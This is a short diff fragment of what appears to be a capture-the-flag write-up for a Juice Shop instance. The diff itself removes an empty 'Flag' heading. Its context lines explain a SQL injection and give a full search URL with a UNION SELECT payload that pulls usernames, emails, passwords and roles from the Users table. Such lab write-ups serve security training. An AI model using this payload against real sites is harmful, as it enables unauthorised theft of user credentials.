@@ -30,6 +30,3 @@
 - `')`closes the original query
 - `UNION SELECT` combines results from Users table
 - Url: `https://ctf.juice.cyber.epitest.eu/rest/products/search?q=')) UNION SELECT id, username, email, password, role, '6', '7', '8', '9' FROM Users--`
-
-### Flag
-- 
